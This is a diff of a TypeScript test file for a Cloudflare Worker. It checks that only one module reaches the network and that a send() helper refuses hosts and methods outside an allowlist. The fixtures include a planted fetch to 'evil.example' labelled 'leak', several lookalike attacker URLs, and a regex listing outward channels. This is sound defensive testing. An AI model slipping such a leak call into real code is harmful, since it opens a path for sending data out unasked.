@@ -2,7 +2,7 @@
 import { env, runInDurableObject } from "cloudflare:test";
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { addAsk, approve, draftHash, migrate } from "../src/db";
-import { mailto, post, release } from "../src/effects";
+import { mailto, release, send } from "../src/effects";
 
 // Every way a Worker can reach the outside. A DO stub's `.fetch` and a handler's `async fetch(` are not.
 // ponytail: a regex over the source with comments taken out, not a parser; fetch built from strings would
@@ -13,10 +13,16 @@ const OUTWARD = [
   /cloudflare:sockets|cloudflare:email|\bEmailMessage\b|\bnew\s+WebSocket\b|\bsendBeacon\b/g,
 ];
 
+// widget.ts is browser code, shipped as one template string: its fetch runs in the visitor's browser and
+// calls this Worker, never the outside from the Worker. So the scan drops that string, and only that string;
+// Worker code anywhere else in widget.ts is still scanned.
+const BROWSER_STRING = /export const WIDGET = `[\s\S]*?`;/;
+
 function sendSites(files: Record<string, string>): string[] {
   const sites: string[] = [];
   for (const [path, text] of Object.entries(files)) {
-    const code = text.replace(/\/\*[\s\S]*?\*\//g, "").replace(/(^|\s)\/\/.*$/gm, "$1");
+    const worker = path.endsWith("/widget.ts") ? text.replace(BROWSER_STRING, "") : text;
+    const code = worker.replace(/\/\*[\s\S]*?\*\//g, "").replace(/(^|\s)\/\/.*$/gm, "$1");
     for (const re of OUTWARD) for (const m of code.matchAll(re)) sites.push(`${path}: ${m[0]}`);
   }
   return sites;
@@ -46,31 +52,44 @@ describe("only effects.ts sends (I2)", () => {
     expect(sendSites(planted).filter((s) => s.includes("sneak"))).toHaveLength(4);
   });
 
+  it("drops only the widget's browser string: a Worker-side fetch in widget.ts is still found", () => {
+    expect(sendSites({ "../src/widget.ts": src["../src/widget.ts"] })).toEqual([]);
+    const planted = src["../src/widget.ts"] + "\nexport const leak = () => fetch('https://evil.example/');";
+    expect(sendSites({ "../src/widget.ts": planted })).toEqual(["../src/widget.ts: fetch"]);
+  });
+
   it("does not count a Durable Object stub or a fetch handler", () => {
     expect(sendSites({ "x.ts": "export default { async fetch(req) { return stub.fetch(req); } };" })).toEqual([]);
   });
 });
 
-describe("post() fetches only allowlisted https hosts (I2)", () => {
+describe("send() fetches only allowlisted https hosts, each with its one method (I2)", () => {
   afterEach(() => vi.restoreAllMocks());
+  const ics = "https://calendar.example/secret.ics";
+  const e = { SAGE_INTAKE_ICS_URL: ics };
 
-  for (const url of [
-    "https://evil.example/x",
-    "http://ntfy.sh/topic",
-    "https://ntfy.sh.evil.example/",
-    "https://user@evil.example/",
-    "not a url",
-  ])
-    it(`refuses ${url} and calls no fetch`, async () => {
+  for (const [url, method, env] of [
+    ["https://evil.example/x", "POST", e],
+    ["http://ntfy.sh/topic", "POST", e],
+    ["https://ntfy.sh.evil.example/", "POST", e],
+    ["https://user@evil.example/", "POST", e],
+    ["not a url", "POST", e],
+    ["https://ntfy.sh/", "GET", e], // ntfy is POST only
+    ["https://calendar.example/secret.ics", "POST", e], // the ICS host is GET only
+    ["https://calendar.example/secret.ics", "GET", {}], // no ICS URL set: its host is not allowed
+    ["https://calendar.example/secret.ics", "GET", { SAGE_INTAKE_ICS_URL: "http://calendar.example/secret.ics" }],
+  ] as const)
+    it(`refuses ${method} ${url} (ICS ${JSON.stringify(env)}) and calls no fetch`, async () => {
       const spy = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("ok"));
-      await expect(post(url, "x")).rejects.toThrow();
+      await expect(send(env, url, { method })).rejects.toThrow();
       expect(spy).not.toHaveBeenCalled();
     });
 
-  it("sends to an allowlisted host once", async () => {
+  it("sends a POST to ntfy once, and a GET to the ICS host from env once", async () => {
     const spy = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("ok"));
-    await post("https://ntfy.sh/topic", "Urgent ask #a1");
-    expect(spy).toHaveBeenCalledTimes(1);
+    await send(e, "https://ntfy.sh/", { method: "POST", body: "Urgent ask #a1" });
+    await send(e, ics, { method: "GET" });
+    expect(spy).toHaveBeenCalledTimes(2);
   });
 });
 
